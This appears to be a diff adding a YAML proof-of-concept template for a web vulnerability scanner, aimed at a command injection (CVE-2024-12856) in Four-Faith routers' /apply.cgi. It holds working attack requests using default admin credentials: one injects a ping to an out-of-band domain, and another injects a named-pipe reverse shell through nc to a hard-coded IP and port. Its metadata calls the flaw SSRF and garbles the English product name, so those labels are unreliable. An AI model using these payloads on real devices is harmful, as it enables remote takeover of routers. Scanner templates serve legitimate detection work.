@@ -1,0 +1,84 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1560
+CVEId: CVE-2024-12856
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /apply.cgi
+    Headers: |-
+      Authorization: Basic YWRtaW46YWRtaW4=
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      adj_time_sec=32&change_action=gozila_cgi&adj_time_day=27&adj_time_mon=10&adj_time_hour=11&adj_time_year=%24%28ping+$oobDomain%29&adj_time_min=35&submit_button=index&action=Save&submit_type=adjust_sys_time
+
+      POST /apply.cgi HTTP/1.1
+      Host:
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36
+      Content-Length: 296
+      Authorization: Basic YWRtaW46YWRtaW4=
+      Content-Type: application/x-www-form-urlencoded
+      Accept-Encoding: gzip
+
+      adj_time_sec=32&change_action=gozila_cgi&adj_time_day=27&adj_time_mon=10&adj_time_hour=11&adj_time_year=%24%28cd+%2Ftmp%2F%3B+mknod+bOY+p%3Bcat+bOY%7C%2Fbin%2Fsh+-i+2%3E%261%7Cnc+192.168.1.206+1270+%3EbOY%3B+rm+bOY%3B%29&adj_time_min=35&submit_button=index&action=Save&submit_type=adjust_sys_time
+    AdditionalParams: ""
+    Remark: 探测请求：SSRF 参数指向反连地址（$oobDomain 由引擎注入）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: oob
+    ResponseIndex: -1
+    Target: body
+    Condition: gt_baseline
+    Content: ""
+    Logic: ""
+    OobWaitMs: 8000
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-918
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - ssrf
+  - auth-bypass
+  - command-injection
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Four-Faith路由器apply存在未授权命令注入漏洞(CVE-2024-12856)
+    Description: |-
+      SSRF 参数指向反连地址（$oobDomain 由引擎注入），反连平台按 token 命中即判定。
+      目标无法出网或反连平台未配置时漏报（安全侧失败）。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app="Four_Faith-Router"
+  en:
+    Name: Four-Faithapply SSRF (OOB)
+    Description: |-
+      The SSRF parameter points at the OOB address ($oobDomain injected by the engine); a token callback confirms it.
+      Misses on targets without egress or when the OOB platform is not configured.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: Four-Faithapply
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://nvd.nist.gov/vuln/detail/CVE-2024-12856
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
